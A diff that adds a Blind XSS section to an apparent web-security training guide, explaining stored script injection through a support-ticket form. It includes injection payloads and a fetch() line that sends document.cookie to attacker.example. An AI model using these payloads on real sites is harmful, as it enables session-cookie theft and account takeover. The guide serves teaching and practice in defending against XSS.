@@ -75,6 +75,66 @@ But an attacker might use it to send `"<script>alert(1)</script>"`
 
 The difference between this example and the one at Reflected XSS is that the attacker uses a request to send the review that will be stored in the database of the server. Later on, when another user accesses the product page, the code behind the website will get from the database all reviews associated with the product and insert them in the HTML response page.
 
+#### Blind XSS
+
+Blind XSS is a form of persistent (or stored) XSS where the malicious payload executes in a different environment from where it was injected, meaning its effectiveness cannot be determined immediately.
+The payload in this case is triggered in the browser of another user, such as an administrator, the moment the page gets loaded on their end.
+
+![Blind XSS First Scenario Steps](../media/blind-xss-inline.png)
+![Blind XSS Second Scenario Steps](../media/blind-xss-external.png)
+![Blind XSS sequence](../media/blind-xss-sequence.gif)
+
+##### Example
+
+Let's say we have a web application with a customer support ticket feature where customers can send suggestions or complaints about the service.
+This feature is represented by a form with two input fields, one for the customer's name and the other for the message itself.
+If the input is not properly sanitized, we would be able to insert scripts into the form that execute on somebody else's computer the moment they open a page loading that input.
+
+Let's say a normal ticket looks like this:
+
+* **Name:** Nancy
+* **Content:** Had a great time there!
+
+If we insert the following payload into one of the input fields:
+
+```html
+<script>alert("Caught you without looking!");</script>
+```
+
+We end up with that JavaScript stored inside the database as seemingly legitimate input.
+The moment this content is retrieved from the database and loaded into an internal HTML page, the script executes instead of being treated as plain text:
+
+```html
+...
+<div class="ticket">
+  <h2><script>alert("Caught you without looking!");</script></h2>
+  <p>Had a great time there!</p>
+</div>
+...
+```
+
+Another example loads an external script:
+
+```html
+...
+<div class="ticket">
+  <h2><script src="https://example.net/additional-code.js"></script></h2>
+  <p>Had a great time there!</p>
+</div>
+...
+```
+
+Here, the `src` attribute inside `<script>` tells the browser to execute the code found at that URL with the privileges of the vulnerable website's origin.
+
+In practice, we never see `alert()` execute on the victim's screen in a Blind XSS attack.
+Instead, real Blind XSS payloads communicate out-of-band by calling back to a server we control (often automated using tools such as XSS Hunter) to confirm execution and exfiltrate data:
+
+```javascript
+fetch('https://attacker.example/c?d=' + encodeURIComponent(document.cookie));
+```
+
+To practice exploiting Blind XSS when session cookies are protected with `HttpOnly`, try the [Night Shift](../drills/night-shift/README.md) drill.
+
 ### DOM XSS
 DOM vulnerabilities usually arise when JavaScript code uses data from the user to construct the DOM / HTML page.
 
